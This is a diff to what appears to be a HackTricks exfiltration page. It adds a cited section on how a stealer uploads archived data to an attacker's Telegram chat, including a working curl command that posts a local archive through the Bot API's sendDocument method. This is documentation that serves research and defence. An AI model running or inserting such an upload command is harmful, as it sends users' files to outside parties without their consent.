@@ -292,6 +292,18 @@ Notes:
 ../generic-methodologies-and-resources/basic-forensic-methodology/specific-software-file-type-tricks/discord-cache-forensics.md
 {{#endref}}
 
+## Telegram Bot API file upload
+
+An observed stealer archived collected data and sent it to an attacker-controlled Telegram chat with the Bot API's `sendDocument` method over HTTPS.<sup>[[16]](#references)[[17]](#references)</sup>
+
+Unlike a write-only webhook, `sendDocument` needs a valid bot token and reachable `chat_id`, accepts a local archive in the multipart/form-data `document` field, currently limits uploads to 50 MB on the hosted API, and reports success in its JSON `ok` field.<sup>[[18]](#references)</sup>
+
+```bash
+curl -sS -X POST "https://api.telegram.org/bot${BOT_TOKEN}/sendDocument" \
+  -F "chat_id=${CHAT_ID}" \
+  -F 'document=@./archive.zip'
+```
+
 ## Registry artifacts as a return channel
 
 When code already executes in a build or documentation worker and can authenticate to a package registry, the registry itself can be a return channel. In the GemStuffer examples, one payload built a **new gem** with fetched response files and attempted to push it through RubyGems' `/api/v1/gems`; another wrote the fetched response into `README.md`, removed its `.yardopts` loader, and attempted to publish a **new version of the same gem**. This is distinct from an installation-time hook and requires a valid publishing credential and outbound registry access.<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
@@ -673,5 +685,8 @@ Then copy-paste the text into the windows-shell and a file called nc.exe will be
 - [13] [JFrog Security Research – GemStuffer analysis](https://research.jfrog.com/post/gemstuffer-openai-rubygems)
 - [14] [RubyGems.org API – gem and webhook methods](https://guides.rubygems.org/rubygems-org-api/)
 - [15] [Bitdefender – 3AM Hits European Schools](https://www.bitdefender.com/en-us/blog/businessinsights/3am-ransomware-hybrid-ai-attack)
+- [16] [Virus Bulletin - Gorbag: Orcs at the border (white paper)](https://virusbulletin.com/uploads/pdf/conference/vb2026/papers/Gorbag-Orcs-at-the-border.pdf)
+- [17] [ESET Research - Gorbag: Orcs at the border harvesting intelligence from Ukraine](https://welivesecurity.com/en/eset-research/gorbag-orcs-border-harvesting-intelligence-ukraine)
+- [18] [Telegram Bot API - sendDocument](https://core.telegram.org/bots/api#senddocument)
 
 {{#include ../banners/hacktricks-training.md}}
